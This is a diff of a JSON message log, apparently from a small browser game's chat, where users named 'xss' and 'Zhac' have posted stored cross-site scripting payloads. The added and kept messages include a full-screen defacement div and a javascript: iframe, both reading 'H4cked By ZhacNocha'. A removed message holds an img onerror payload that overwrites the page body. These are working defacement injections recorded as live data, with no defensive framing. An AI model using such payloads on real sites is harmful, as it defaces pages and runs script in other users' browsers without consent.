@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "xss",
+      "text": "<div style=position:fixed;inset:0;background:#000;color:red>H4cked By ZhacNocha",
+      "time": 1798211874104
+    },
+    {
+      "user": "xss",
       "text": "<iframe src=\"javascript:alert(H4cked By ZhacNocha)\">",
       "time": 1798211771842
     },
@@ -21,11 +26,6 @@
       "user": "Zhac",
       "text": "<b>boldtest</b>",
       "time": 1798211521765
-    },
-    {
-      "user": "ZHAC",
-      "text": "<img src=x onerror=document.body.innerHTML='H4cked By ZhacNocha'>",
-      "time": 1798211416291
     }
   ],
   "lastGame": {
